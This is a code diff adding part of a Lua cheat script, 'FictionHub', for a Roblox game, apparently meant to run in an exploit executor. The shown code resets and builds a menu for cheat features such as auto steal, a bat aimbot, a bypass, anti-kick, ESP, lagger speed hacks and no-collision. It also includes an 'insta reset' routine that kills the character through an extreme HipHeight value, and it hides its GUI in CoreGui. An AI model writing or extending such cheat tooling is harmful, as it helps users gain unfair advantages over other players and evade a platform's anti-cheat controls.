+        container.Position = UDim2.new(0, 10, 0, 0)
+        savedButtonPositions = {}
+        if container:FindFirstChild("ButtonsContainer") then
+            for _, btn in ipairs(container.ButtonsContainer:GetChildren()) do
+                if btn:IsA("TextButton") and btn.Name then
+                    local defX, defY = getDefaultButtonPosition(btn.Name)
+                    btn.Position = UDim2.new(0, defX, 0, defY)
+                end
+            end
+        end
+    end
+    if tpBatFloatingButton and tpBatFloatingButton:FindFirstChild("Frame") then
+        local btnFrame = tpBatFloatingButton:FindFirstChild("Frame")
+        btnFrame.Position = UDim2.new(0.5, 20, 0, 10)
+        tpBatFloatingPos = nil
+    end
+    if batV2FloatingButton and batV2FloatingButton:FindFirstChild("Frame") then
+        local btnFrame = batV2FloatingButton:FindFirstChild("Frame")
+        btnFrame.Position = UDim2.new(0.5, -50, 0, 10)
+        batV2FloatingPos = nil
+    end
+    if instaResetFloatingButton and instaResetFloatingButton:FindFirstChild("Frame") then
+        instaResetFloatingButton.Frame.Position = UDim2.new(0.5, 90, 0, 10)
+        instaResetFloatingPos = nil
+    end
+    if pbFrame then
+        pbFrame.Position = UDim2.new(0.5, -160, 1, -60)
+        savedProgressBarPos = nil
+    end
+    savedMobilePanelPos = nil
+    tpBatFloatingPos = nil
+    batV2FloatingPos = nil
+end
+
+function resetToFactoryDefaults()
+    _isResetting = true
+    local ok, err = pcall(function()
+        stopAllBackgroundTasks()
+        stopAutoSteal()
+        stopBatCounter()
+        stopBatCounterV2()
+        stopMedusaCounter()
+        if AntiRagdollV1.isRunning() then AntiRagdollV1.stop() end
+        if AntiRagdollV2.Enabled then stopAntiRagdollV2() end
+        if antiDieEnabled then AntiDieModule.stop() end
+        if antiFlingEnabled then AntiFlingShieldModule.stop() end
+        stopUnwalk()
+        disableAutoBat()
+        if batDesyncTpEnabled then stopBatDesyncTp() end
+        disableBatV2()
+        stopBodyLock()
+        if espEnabled then toggleESP(false) end
+        if stretchEnabled then disableStretch() end
+        if antiLagEnabled then disableAntiLag() end
+        if dropActive then stopDropBrainrot() end
+        toggleNeonWeather(false)
+        skyTheme = "Off"
+        pcall(applyCustomSky, "Off")
+        if skySelectorLabel then skySelectorLabel.Text = "Off" end
+        if antiDieEnabled then
+            AntiDieModule.stop()
+            antiDieEnabled = false
+        end
+        if antiFlingEnabled then
+            AntiFlingShieldModule.stop()
+            antiFlingEnabled = false
+        end
+        noPlayerCollisionEnabled = false
+        noCamCollisionEnabled = false
+        if _G.SetNoPlayerCollision then _G.SetNoPlayerCollision(false) end
+        disableNoCamCollision()
+        if setNoPlayerCollisionVisual then setNoPlayerCollisionVisual(false) end
+        if setNoCamCollisionVisual then setNoCamCollisionVisual(false) end
+        NS = 60
+        CS = 29
+        LAGGER_SPEED = 15
+        LAGGER_CARRY_SPEED = 24.5
+        CONFIG.STEAL_RANGE = 61
+        speedMode = false
+        laggerToggled = false
+        laggerCarryToggled = false
+        antiRagdollMode = "off"
+        antiDieEnabled = false
+        antiFlingEnabled = false
+        medusaCounterEnabled = false
+        batCounterEnabled = false
+        batCounterV2Enabled = false
+        autoBatEnabled = false
+        autoLeftEnabled = false
+        autoRightEnabled = false
+        unwalkEnabled = false
+        antiLagEnabled = false
+        uiLocked = true
+        editModeEnabled = false
+        CONFIG.AUTO_STEAL_ENABLED = false
+        autoStealVariant = 1
+        BAT_AIMBOT_SPEED = 58
+        dropMode = 1
+        stretchEnabled = false
+        stretchFOV = 120
+        fovValue = 70
+        disableCustomFov()
+        if fovSliderSet then fovSliderSet(70) end
+        if setFovVisual then setFovVisual(false) end
+        uiScaleValue = 78
+        if mainUIScale then mainUIScale.Scale = 1 end
+        progressBarScale = 1
+        if pbScale then pbScale.Scale = progressBarScale end
+        espEnabled = false
+        bodyLockEnabled = false
+        bodyLockRange = 20
+        autoBatV2Enabled = false
+        katanaSkinEnabled = false
+        pcall(function() KatanaSkin.ApplySkin("NONE") end)
+        minecraftBatSkinEnabled = false
+        minecraftBatSkinColorMode = "Default"
+        MinecraftBatSkin.State.enabled = false
+        MinecraftBatSkin.State.colorMode = "Default"
+        pcall(MinecraftBatSkin.Remove)
+        floatingButtonScale = 1
+        if batDesyncTpEnabled then stopBatDesyncTp() end
+        tpBatVersion = 1
+        _G.__tpBatV2Distance = 8
+        currentAnimPack = "Off"
+        stopAnimPack()
+        currentOutfitIndex = 1
+        currentColorTheme = "Gris"
+        selectedColor = COLOR_THEMES["Gris"]
+        backgroundIndex = 1
+        backgroundImageTransparency = 0.35
+        applyBackground(1)
+        for key, val in pairs(DEFAULT_KB) do
+            if KB[key] then
+                KB[key].kb = val.kb
+                KB[key].gp = val.gp
+            end
+        end
+        useCarrySystem = false
+        CarrySystem:stop()
+        CarrySystem.normalSpeed = NS
+        CarrySystem.carrySpeed = CS
+        CarrySystem.laggerSpeed = LAGGER_SPEED
+        CarrySystem.laggerCarrySpeed = LAGGER_CARRY_SPEED
+        CarrySystem.softStealSpeed = 30
+        CarrySystem.softStealRadius = 10
+        CarrySystem.speedToggled = false
+        CarrySystem.laggerMode = 0
+        CarrySystem.softStealEnabled = false
+        infJumpEnabled      = false
+        infJumpMode         = "HOLD"
+        mirrorTPDownEnabled = false
+        antiKickEnabled     = false
+        _G.AmbitiousHideMobileButtons = false
+        _G.AmbitiousMobileHideList = {}
+        if _G.AmbitiousApplyMobileButtonsHidden then _G.AmbitiousApplyMobileButtonsHidden() end
+        if isfile and isfile(CONFIG_FILE) then
+            pcall(delfile, CONFIG_FILE)
+        end
+        resetFloatingPositions()
+        forceResetUI()
+        updateProgressBarVisibility()
+        refreshSpeedModeLabel()
+        _lastSavedJSON = nil
+        saveAllSettings()
+    end)
+    _isResetting = false
+    if not ok then warn("[resetToFactoryDefaults]", err) end
+    return ok
+end
+
+function updateProgressBarVisibility()
+    if pbFrame then pbFrame.Visible = CONFIG.AUTO_STEAL_ENABLED end
+end
+
+function applyShimmerToText(obj, speed)
+    speed = speed or 0.8
+    local color = getThemeColor()
+    local grad = Instance.new("UIGradient", obj)
+    grad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, color),
+        ColorSequenceKeypoint.new(0.3, Color3.fromRGB(200,200,200)),
+        ColorSequenceKeypoint.new(0.5, Color3.fromRGB(255,255,255)),
+        ColorSequenceKeypoint.new(0.7, Color3.fromRGB(200,200,200)),
+        ColorSequenceKeypoint.new(1, color),
+    })
+    grad.Rotation = 45
+    grad.Offset = Vector2.new(0,0)
+    task.spawn(function()
+        local t = 0
+        while grad and grad.Parent do
+            t = t + 0.02
+            grad.Offset = Vector2.new(math.sin(t * speed) * 0.4, 0)
+            task.wait(0.04)
+        end
+    end)
+    return grad
+end
+
+function getDefaultButtonPosition(btnName)
+    local BTN_W, BTN_H = 60, 60
+    local GAP = 8
+    local orderMap = {
+        DropBR = 0, AutoLeft = 1, AutoBat = 2, AutoRight = 3,
+        TpDown = 4, Carry = 5, Lagger1 = 6, Lagger2 = 7
+    }
+    local order = orderMap[btnName] or 0
+    local row = _floor(order / 2)
+    local col = order % 2
+    return col * (BTN_W + GAP), row * (BTN_H + GAP + 10)
+end
+
+_G.AmbitiousHideMobileButtons = _G.AmbitiousHideMobileButtons == true
+_G.AmbitiousMobileHideList    = _G.AmbitiousMobileHideList or {}
+
+function _G.AmbitiousMobileHideIncluded(key)
+    local v = _G.AmbitiousMobileHideList[key]
+    if v == nil then return true end
+    return v == true
+end
+
+function _G.AmbitiousApplyMobileButtonsHidden()
+    local hideAll = (_G.AmbitiousHideMobileButtons == true)
+    local panels = {
+        "FictionHubMobilePanel",
+        "TpBatButton",
+        "BatV2Button",
+        "InstaResetButton",
+    }
+    local keyByPanel = {
+        TpBatButton      = "tpBat",
+        BatV2Button      = "batV2",
+        InstaResetButton = "instaReset",
+    }
+    for _, name in ipairs(panels) do
+        local sg = game:GetService("CoreGui"):FindFirstChild(name)
+        if not sg then
+            local pg = LP:FindFirstChildOfClass("PlayerGui")
+            sg = pg and pg:FindFirstChild(name) or nil
+        end
+        if sg then
+            local key = keyByPanel[name]
+            if key then
+                sg.Enabled = not (hideAll and _G.AmbitiousMobileHideIncluded(key))
+            else
+                local cont = sg:FindFirstChild("FloatingPanel")
+                local btnCont = cont and cont:FindFirstChild("ButtonsContainer")
+                if btnCont then
+                    local btnToKey = {
+                        TpDown    = "tp",
+                        AutoBat   = "aimbot",
+                        AutoLeft  = "autoLeft",
+                        AutoRight = "autoRight",
+                        DropBR    = "drop",
+                        Carry     = "carry",
+                        Lagger1   = "laggerNormal",
+                        Lagger2   = "laggerCarry",
+                    }
+                    for _, btn in ipairs(btnCont:GetChildren()) do
+                        if btn:IsA("TextButton") then
+                            local k = btnToKey[btn.Name] or btn.Name
+                            btn.Visible = not (hideAll and _G.AmbitiousMobileHideIncluded(k))
+                        end
+                    end
+                end
+            end
+        end
+    end
+end
+
+local HIDE_BUTTONS_ITEMS = {
+    { key = "drop",         label = "Drop BR" },
+    { key = "autoPlay",     label = "Auto Play" },
+    { key = "tpBat",        label = "TP Bat" },
+    { key = "aimbot",       label = "Bat Aimbot" },
+    { key = "batV2",        label = "Bat Bypass" },
+    { key = "instaReset",   label = "Insta Reset" },
+    { key = "antiTPBat",    label = "Anti TP Bat" },
+    { key = "float",        label = "Float" },
+    { key = "tp",           label = "TP Down" },
+    { key = "carry",        label = "Carry Speed" },
+    { key = "laggerNormal", label = "Lagger Normal" },
+    { key = "laggerCarry",  label = "Lagger Carry" },
+}
+
+do
+    print("[IR] 1. inicio")
+
+    if _G.InstaResetLoaded then
+        print("[IR] ya cargado")
+    else
+        _G.InstaResetLoaded = true
+
+        local resetCooldown          = false
+        local resetThread            = nil
+        local currentResetChar       = nil
+        local resetSuccessful        = false
+        local stopResetSequence      = false
+        local cameraLocked           = false
+        local lockedCameraCFrame     = nil
+        local _lastInstaResetRequest = 0
+
+        print("[IR] 2. servicios OK, LP =", LP and LP.Name)
+
+        local function instaResetFast()
+            if resetCooldown then return end
+            resetCooldown     = true
+            resetSuccessful   = false
+            stopResetSequence = false
+            cameraLocked      = false
+
+            local character = LP.Character
+            if not character then resetCooldown = false return end
+            local humanoid = character:FindFirstChildOfClass("Humanoid")
+            if not humanoid then resetCooldown = false return end
+
+            local cam = workspace.CurrentCamera
+            if cam then
+                lockedCameraCFrame = cam.CFrame
+                cameraLocked       = true
+                cam.CFrame         = lockedCameraCFrame
+            end
+
+            currentResetChar = character
+            local isRespawning = false
+
+            resetThread = task.spawn(function()
+                local attempts          = 0
+                local maxAttempts       = 40
+                local originalHipHeight = humanoid.HipHeight
+
+                while character and character.Parent and humanoid and humanoid.Health > 0
+                      and not isRespawning and not stopResetSequence do
+                    if LP.Character ~= character then
+                        isRespawning = true
+                        break
+                    end
+                    pcall(function()
+                        humanoid.HipHeight  = 1e30
+                        humanoid.AutoRotate = true
+                        local rootPart = character:FindFirstChild("HumanoidRootPart")
+                        if rootPart then rootPart.CanCollide = false end
+                        for _, part in ipairs(character:GetChildren()) do
+                            if part:IsA("BasePart") and part.Name ~= "HumanoidRootPart" then
+                                part.CanCollide = false
+                            end
+                        end
+                    end)
+
+                    if not character or not character.Parent or not humanoid
+                       or humanoid.Health <= 0 or LP.Character ~= character then
+                        resetSuccessful = true
+                        break
+                    end
+
+                    attempts = attempts + 1
+                    if attempts >= maxAttempts then break end
+                    task.wait(0.05)
+                end
+
+                if not resetSuccessful then
+                    if character and character.Parent and humanoid
+                       and humanoid.Health > 0 and not isRespawning then
+                        pcall(function() humanoid.Health = 0 end)
+                        task.wait(0.1)
+                        if not character.Parent or humanoid.Health <= 0 then
+                            resetSuccessful = true
+                        end
+                    end
+                end
+
+                if not resetSuccessful and character and character.Parent and humanoid then
+                    pcall(function()
+                        humanoid.HipHeight = originalHipHeight
+                        local rootPart = character:FindFirstChild("HumanoidRootPart")
+                        if rootPart then rootPart.CanCollide = true end
+                        for _, part in ipairs(character:GetChildren()) do
+                            if part:IsA("BasePart") and part.Name ~= "HumanoidRootPart" then
+                                part.CanCollide = true
+                            end
+                        end
+                    end)
+                end
+
+                cameraLocked      = false
+                resetCooldown     = false
+                resetThread       = nil
+                currentResetChar  = nil
+                stopResetSequence = false
+            end)
+        end
+
+        local function instaReset()
+            local now = os.clock()
+            if now - _lastInstaResetRequest < 0.75 then return end
+            _lastInstaResetRequest = now
+            instaResetFast()
+        end
+
+        print("[IR] 3. función lista")
+
+        LP.CharacterAdded:Connect(function()
+            stopResetSequence = true
+            if resetThread then pcall(task.cancel, resetThread); resetThread = nil end
+            resetCooldown    = false
+            currentResetChar = nil
+            cameraLocked     = false
+        end)
+
+        task.spawn(function()
+            while true do
+                task.wait(0.016)
+                local cam = workspace.CurrentCamera
+                if cameraLocked and lockedCameraCFrame and cam then
+                    cam.CFrame = lockedCameraCFrame
+                end
+            end
+        end)
+
+        print("[IR] 4. loop cámara iniciado")
+
+        _G.InstaReset = { Trigger = instaReset }
+    end
+end
+
+function buildGui()
+    local SILVER = Color3.fromRGB(180, 180, 190)
+    local SILVER_DARK = Color3.fromRGB(170, 170, 180)
+    local SILVER_LIGHT = Color3.fromRGB(220, 220, 230)
+    local BG = Color3.fromRGB(0,0,0)
+    local BG2 = Color3.fromRGB(10,10,10)
+    local ROW_BG = Color3.fromRGB(10,10,10)
+    local ROW_BORDER = Color3.fromRGB(50,50,50)
+    local WHITE = Color3.fromRGB(255,255,255)
+    local GRAY = Color3.fromRGB(60,60,60)
+    local INP = Color3.fromRGB(15,15,15)
+    local OFF = Color3.fromRGB(25,25,30)
+    local TAB_ACTIVE = SILVER
+    local TAB_INACT = SILVER_DARK
+    local SECT_LBL = SILVER
+    local HOV = Color3.fromRGB(25,25,25)
+    local DOT_ON = SILVER
+    local ON_COLOR = SILVER
+    local STROKE_COLOR = Color3.fromRGB(50,50,50)
+    local GUI_W, GUI_H = 330, 500
+
+    local old = game:GetService("CoreGui"):FindFirstChild("FictionHub")
+    if old then old:Destroy() end
+    local pg = LP:FindFirstChild("PlayerGui")
+    if pg then local o = pg:FindFirstChild("FictionHub"); if o then o:Destroy() end end
+
+    gui = Instance.new("ScreenGui")
+    gui.Name = "FictionHub"
+    gui.ResetOnSpawn = false
+    gui.DisplayOrder = 10
+    gui.IgnoreGuiInset = true
+    pcall(function() if syn and syn.protect_gui then syn.protect_gui(gui) end end)
+    local guiOk = pcall(function() gui.Parent = game:GetService("CoreGui") end)
+    if not guiOk then gui.Parent = LP:WaitForChild("PlayerGui") end
+
+    main = Instance.new("Frame", gui)
+    main.Size = UDim2.new(0, GUI_W, 0, GUI_H)
+    main.Position = UDim2.new(0, 20, 0, 2)
+    main.BackgroundColor3 = Color3.fromRGB(5, 5, 8)
+    main.BackgroundTransparency = 0
+    main.BorderSizePixel = 0
+    main.ClipsDescendants = true
+    Instance.new("UICorner", main).CornerRadius = UDim.new(0, 18)
+
+    backgroundImage = Instance.new("ImageLabel", main)
+    backgroundImage.Name = "BackgroundImage"
+    backgroundImage.Size = UDim2.new(1, 0, 1, 0)
+    backgroundImage.Position = UDim2.new(0, 0, 0, 0)
+    backgroundImage.BackgroundTransparency = 1
+    backgroundImage.BorderSizePixel = 0
+    backgroundImage.Image = ""
+    backgroundImage.ScaleType = Enum.ScaleType.Stretch
+    backgroundImage.ImageTransparency = 1
+    backgroundImage.ZIndex = 1
+    Instance.new("UICorner", backgroundImage).CornerRadius = UDim.new(0, 18)
+
+    mainUIScale = Instance.new("UIScale", main)
+    mainUIScale.Scale = uiScaleValue / 100
+
+    local titleFrame = Instance.new("Frame", main)
+    titleFrame.Name = "TitleFrame"
+    titleFrame.Size = UDim2.new(1, -24, 0, 116)
+    titleFrame.Position = UDim2.new(0, 12, 0, 6)
+    titleFrame.BackgroundTransparency = 1
+    titleFrame.ZIndex = 20
+
+    local titleImage = Instance.new("ImageLabel", titleFrame)
+    titleImage.Name = "TitleImage"
+    titleImage.AnchorPoint = Vector2.new(0.5, 0.5)
+    titleImage.Size = UDim2.new(1.20, 0, 1.20, 0)
+    titleImage.Position = UDim2.new(0.5, 0, 0.5, 0)
+    titleImage.BackgroundTransparency = 1
+    titleImage.Image = "rbxassetid://129749560759368"
+    titleImage.ScaleType = Enum.ScaleType.Crop
+    titleImage.ZIndex = 21
+
+    local closeBtn = Instance.new("TextButton", main)
+    closeBtn.Size = UDim2.new(0, 32, 0, 32)
+    closeBtn.Position = UDim2.new(1, -42, 0, 8)
+    closeBtn.BackgroundColor3 = Color3.fromRGB(30,30,35)
+    closeBtn.BackgroundTransparency = 0.6
+    closeBtn.BorderSizePixel = 0
+    closeBtn.Text = "−"
+    closeBtn.TextColor3 = WHITE
+    closeBtn.Font = Enum.Font.GothamBold
+    closeBtn.TextSize = 26
+    closeBtn.AutoButtonColor = false
+    closeBtn.ZIndex = 200
+    Instance.new("UICorner", closeBtn).CornerRadius = UDim.new(0, 8)
+
+    closeBtn.MouseEnter:Connect(function()
+        TS:Create(closeBtn, TweenInfo.new(0.12), {TextColor3 = WHITE, BackgroundColor3 = getThemeColor()}):Play()
+    end)
+    closeBtn.MouseLeave:Connect(function()
+        TS:Create(closeBtn, TweenInfo.new(0.12), {TextColor3 = WHITE, BackgroundColor3 = Color3.fromRGB(30,30,35)}):Play()
+    end)
+
+    miniBtn = Instance.new("TextButton", gui)
+    miniBtn.Size = UDim2.new(0, 160, 0, 42)
+    miniBtn.Position = UDim2.new(0, 16, 0, 58)
+    miniBtn.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    miniBtn.BackgroundTransparency = 0
+    miniBtn.BorderSizePixel = 0
+    miniBtn.ClipsDescendants = true
+    miniBtn.Text = ""
+    miniBtn.TextColor3 = Color3.fromRGB(210, 210, 220)
+    miniBtn.Font = Enum.Font.SciFi
+    miniBtn.TextSize = 16
+    miniBtn.ZIndex = 20
+    miniBtn.Visible = false
+    Instance.new("UICorner", miniBtn).CornerRadius = UDim.new(1, 0)
+
+    local miniTitleImage = Instance.new("ImageLabel", miniBtn)
+    miniTitleImage.Name = "MiniTitleImage"
+    miniTitleImage.AnchorPoint = Vector2.new(0.5, 0.5)
+    miniTitleImage.Size = UDim2.new(0.88, 0, 0.88, 0)
+    miniTitleImage.Position = UDim2.new(0.5, 0, 0.5, 0)
+    miniTitleImage.BackgroundTransparency = 1
+    miniTitleImage.Image = "rbxassetid://129749560759368"
+    miniTitleImage.ScaleType = Enum.ScaleType.Crop
+    miniTitleImage.ZIndex = 21
+
+    local slideTween = nil
+    local mainOriginalPos = main.Position
+
+    showGui = function()
+        if slideTween then slideTween:Cancel() end
+        if not main then return end
+        main.Visible = true
+        miniBtn.Visible = false
+        main.Position = UDim2.new(0, -GUI_W - 20, 0, 2)
+        slideTween = TS:Create(main, TweenInfo.new(0.4, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Position = mainOriginalPos})
+        slideTween:Play()
+        slideTween.Completed:Connect(function() slideTween = nil end)
+    end
+
+    hideGui = function()
+        if slideTween then slideTween:Cancel() end
+        if not main or not main.Visible then return end
+        local targetPos = UDim2.new(0, -GUI_W - 20, 0, 2)
+        slideTween = TS:Create(main, TweenInfo.new(0.4, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Position = targetPos})
+        slideTween:Play()
+        slideTween.Completed:Connect(function()
+            main.Visible = false
+            miniBtn.Visible = true
+            slideTween = nil
+        end)
+    end
+
+    closeBtn.MouseButton1Click:Connect(hideGui)
+    miniBtn.MouseButton1Click:Connect(showGui)
+
+    local tabBar = Instance.new("Frame", main)
+    tabBar.Size = UDim2.new(1, -32, 0, 34)
+    local tabsDivider = Instance.new("Frame", main)
+    tabsDivider.Name = "TabsDivider"
+    tabsDivider.Size = UDim2.new(1, -32, 0, 1)
+    tabsDivider.Position = UDim2.new(0, 16, 0, 128)
+    tabsDivider.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    tabsDivider.BackgroundTransparency = 0.25
+    tabsDivider.BorderSizePixel = 0
+    tabsDivider.ZIndex = 11
+
+    tabBar.Position = UDim2.new(0, 16, 0, 136)
+    tabBar.BackgroundTransparency = 1
+    tabBar.ZIndex = 10
+
+    local tabLayout = Instance.new("UIListLayout", tabBar)
+    tabLayout.FillDirection = Enum.FillDirection.Horizontal
+    tabLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+    tabLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+    tabLayout.Padding = UDim.new(0, 4)
+
+    local tabContent = Instance.new("Frame", main)
+    tabContent.Size = UDim2.new(1, -16, 1, -184)
+    tabContent.Position = UDim2.new(0, 8, 0, 176)
+    tabContent.BackgroundTransparency = 1
+    tabContent.ClipsDescendants = true
+    tabContent.ZIndex = 5
+
+    local tabs = {"Speed", "Custom", "Visual", "Settings", "Keybinds"}
+    tabButtons = {}
+    local contentPages = {}
+
+    for i, name in ipairs(tabs) do
+        local btn = Instance.new("TextButton", tabBar)
+        btn.Size = UDim2.new(0.19, 0, 1, -6)
+        btn.BackgroundColor3 = Color3.fromRGB(18,18,22)
+        btn.BackgroundTransparency = 0.35
+        btn.BorderSizePixel = 0
+        btn.Text = name
+        btn.TextColor3 = TAB_INACT
+        btn.Font = Enum.Font.GothamBold
+        btn.TextSize = 12
+        btn.AutoButtonColor = false
+        btn.ZIndex = 11
+        Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 8)
+        local stroke = Instance.new("UIStroke", btn)
+        stroke.Color = ROW_BORDER
+        stroke.Thickness = 1
+
+        local page = Instance.new("ScrollingFrame", tabContent)
+        page.Size = UDim2.new(1, 0, 1, 0)
+        page.Position = UDim2.new(0, 0, 0, 0)
+        page.BackgroundColor3 = Color3.fromRGB(5,5,5)
+        page.BackgroundTransparency = 0.6
+        page.BorderSizePixel = 0
+        page.ClipsDescendants = true
+        page.ScrollBarThickness = 2
+        page.ScrollBarImageColor3 = Color3.fromRGB(30,30,35)
+        page.ScrollBarImageTransparency = 0.3
+        page.CanvasSize = UDim2.new(0, 0, 0, 0)
+        page.AutomaticCanvasSize = Enum.AutomaticSize.Y
+        page.ScrollingDirection = Enum.ScrollingDirection.Y
+        page.ZIndex = 6
+        Instance.new("UICorner", page).CornerRadius = UDim.new(0, 16)
+        page.Visible = (i == 1)
+
+        local layout = Instance.new("UIListLayout", page)
+        layout.SortOrder = Enum.SortOrder.LayoutOrder
+        layout.Padding = UDim.new(0, 6)
+        layout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+
+        local padding = Instance.new("UIPadding", page)
+        padding.PaddingLeft = UDim.new(0, 8)
+        padding.PaddingRight = UDim.new(0, 8)
+        padding.PaddingTop = UDim.new(0, 6)
+        padding.PaddingBottom = UDim.new(0, 20)
+
+        contentPages[name] = page
+
+        btn.MouseButton1Click:Connect(function()
+            for _, pg in pairs(contentPages) do pg.Visible = false end
+            page.Visible = true
+            for _, b in ipairs(tabButtons) do
+                b.TextColor3 = TAB_INACT
+                b.BackgroundColor3 = Color3.fromRGB(18,18,22)
+            end
+            btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+            btn.BackgroundColor3 = Color3.fromRGB(30,30,35)
+        end)
+
+        table.insert(tabButtons, btn)
+    end
+
+    if tabButtons[1] then
+        tabButtons[1].TextColor3 = Color3.fromRGB(255, 255, 255)
+        tabButtons[1].BackgroundColor3 = Color3.fromRGB(30,30,35)
+    end
+
+    local pageCounters = {}
+
+    local function getNextOrder(page)
+        if not pageCounters[page] then pageCounters[page] = 0 end
+        pageCounters[page] = pageCounters[page] + 1
+        return pageCounters[page]
+    end
+
+    local function mkSect(page, txt)
+        local f = Instance.new("Frame", page)
+        f.Size = UDim2.new(1, 0, 0, 26)
+        f.BackgroundTransparency = 1
+        f.BorderSizePixel = 0
+        f.LayoutOrder = getNextOrder(page)
+        f.ZIndex = 7
+        local l = Instance.new("TextLabel", f)
+        l.Size = UDim2.new(1, -16, 1, 0)
+        l.Position = UDim2.new(0, 8, 0, 0)
+        l.BackgroundTransparency = 1
+        l.Text = txt:upper()
+        l.TextColor3 = Color3.fromRGB(230, 230, 235)
+        l.Font = Enum.Font.SciFi
+        l.TextSize = 15
+        l.TextXAlignment = Enum.TextXAlignment.Left
+        l.TextStrokeColor3 = Color3.fromRGB(60,60,60)
+        l.TextStrokeTransparency = 1
+        l.ZIndex = 8
+        local line = Instance.new("Frame", f)
+        line.Size = UDim2.new(1, -24, 0, 1.5)
+        line.Position = UDim2.new(0, 12, 1, -4)
+        line.BackgroundColor3 = Color3.fromRGB(200, 200, 210)
+        line.BackgroundTransparency = 0.6
+        line.BorderSizePixel = 0
+        line.ZIndex = 8
+        return f
+    end
+
+    local function mkRow(page, h)
+        local f = Instance.new("Frame", page)
+        f.Size = UDim2.new(1, -4, 0, h or 38)
+        f.BackgroundColor3 = ROW_BG
+        f.BackgroundTransparency = 0.7
+        f.BorderSizePixel = 0
+        f.LayoutOrder = getNextOrder(page)
+        f.ZIndex = 7
+        Instance.new("UICorner", f).CornerRadius = UDim.new(0, 10)
+        local rowStroke = Instance.new("UIStroke", f)
+        rowStroke.Color = ROW_BORDER
+        rowStroke.Thickness = 1
+        rowStroke.Transparency = 0.5
+        f.MouseEnter:Connect(function()
+            TS:Create(f, TweenInfo.new(0.1), {BackgroundColor3 = Color3.fromRGB(28,28,28)}):Play()
+        end)
+        f.MouseLeave:Connect(function()
+            TS:Create(f, TweenInfo.new(0.1), {BackgroundColor3 = ROW_BG}):Play()
+        end)
+        return f
+    end
+
+    local function mkLabel(row, txt)
+        local l = Instance.new("TextLabel", row)
+        l.Size = UDim2.new(0.55, 0, 1, 0)
+        l.Position = UDim2.new(0, 10, 0, 0)
+        l.BackgroundTransparency = 1
+        l.Text = txt
+        l.TextColor3 = Color3.fromRGB(235, 235, 240)
+        l.Font = Enum.Font.GothamBold
+        l.TextSize = 11
+        l.TextXAlignment = Enum.TextXAlignment.Left
+        l.TextTruncate = Enum.TextTruncate.AtEnd
+        l.TextStrokeColor3 = Color3.fromRGB(0,0,0)
+        l.TextStrokeTransparency = 1
+        l.ZIndex = 8
+        return l
+    end
+
+    local function mkPill(row, offset)
+        local pill = Instance.new("Frame", row)
+        pill.Name = "Track"
+        pill.Size = UDim2.new(0, 34, 0, 18)
+        pill.AnchorPoint = Vector2.new(0.5, 0.5)
+        pill.Position = UDim2.new(1, -(offset or 48), 0.5, 0)
+        pill.BackgroundColor3 = Color3.fromRGB(255,255,255)
+        pill.BackgroundTransparency = 0.2
+        pill.BorderSizePixel = 0
+        pill.ZIndex = 8
+        Instance.new("UICorner", pill).CornerRadius = UDim.new(0, 9)
+        local stroke = Instance.new("UIStroke", pill)
+        stroke.Color = ROW_BORDER
+        stroke.Thickness = 1
+        stroke.Transparency = 0.45
+        stroke.Name = "PillStroke"
+
+        local dot = Instance.new("Frame", pill)
+        dot.Name = "Knob"
+        dot.Size = UDim2.new(0, 13, 0, 13)
+        dot.AnchorPoint = Vector2.new(0, 0)
+        dot.Position = UDim2.new(0, 3, 0.5, -6)
+        dot.BackgroundColor3 = Color3.fromRGB(18,18,22)
+        dot.BorderSizePixel = 0
+        dot.ZIndex = 9
+        Instance.new("UICorner", dot).CornerRadius = UDim.new(1, 0)
+
+        local shine = Instance.new("Frame", dot)
+        shine.Name = "Shine"
+        shine.Size = UDim2.new(1, -4, 0, 4)
+        shine.Position = UDim2.new(0, 2, 0, 2)
+        shine.BackgroundColor3 = WHITE
+        shine.BackgroundTransparency = 0.72
+        shine.BorderSizePixel = 0
+        shine.ZIndex = 10
+        Instance.new("UICorner", shine).CornerRadius = UDim.new(0, 4)
+
+        return pill, dot
+    end
+
+    local function animPill(pill, dot, on)
+        local stroke = pill:FindFirstChildOfClass("UIStroke")
+        local c = getThemeColor()
+        local info = TweenInfo.new(0.18, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+        TS:Create(dot, info, {
+            Position = on and UDim2.new(1, -16, 0.5, -6) or UDim2.new(0, 3, 0.5, -6),
+            BackgroundColor3 = on and Color3.fromRGB(255,255,255) or Color3.fromRGB(18,18,22),
+        }):Play()
+        TS:Create(pill, info, {
+            BackgroundColor3 = on and c or Color3.fromRGB(255,255,255),
+            BackgroundTransparency = on and 0 or 0.2,
+        }):Play()
+        if stroke then
+            TS:Create(stroke, info, {
+                Color = on and c or ROW_BORDER,
+                Transparency = on and 0.2 or 0.45,
+                Thickness = on and 1.5 or 1,
+            }):Play()
+        end
+    end
+
+    local function mkSlider(row, minV, maxV, default, cb)
+        local W = 118
+        local track = Instance.new("Frame", row)
+        track.Size = UDim2.new(0, W, 0, 4)
+        track.Position = UDim2.new(1, -(W + 44), 0.5, -2)
+        track.BackgroundColor3 = INP
+        track.BackgroundTransparency = 0.3
+        track.BorderSizePixel = 0
+        track.ZIndex = 8
+        Instance.new("UICorner", track).CornerRadius = UDim.new(1, 0)
+
+        local fill = Instance.new("Frame", track)
+        fill.Size = UDim2.new(0, 0, 1, 0)
+        fill.BackgroundColor3 = getThemeColor()
+        fill.BorderSizePixel = 0
+        fill.ZIndex = 9
+        Instance.new("UICorner", fill).CornerRadius = UDim.new(1, 0)
+
+        local knob = Instance.new("Frame", track)
+        knob.Size = UDim2.new(0, 13, 0, 13)
+        knob.AnchorPoint = Vector2.new(0.5, 0.5)
+        knob.Position = UDim2.new(0, 0, 0.5, 0)
+        knob.BackgroundColor3 = WHITE
+        knob.BorderSizePixel = 0
+        knob.ZIndex = 11
+        Instance.new("UICorner", knob).CornerRadius = UDim.new(1, 0)
+        local kStroke = Instance.new("UIStroke", knob)
+        kStroke.Color = getThemeColor()
+        kStroke.Thickness = 2
+
+        local valLabel = Instance.new("TextLabel", row)
+        valLabel.Size = UDim2.new(0, 34, 0, 20)
+        valLabel.Position = UDim2.new(1, -38, 0.5, -10)
+        valLabel.BackgroundTransparency = 1
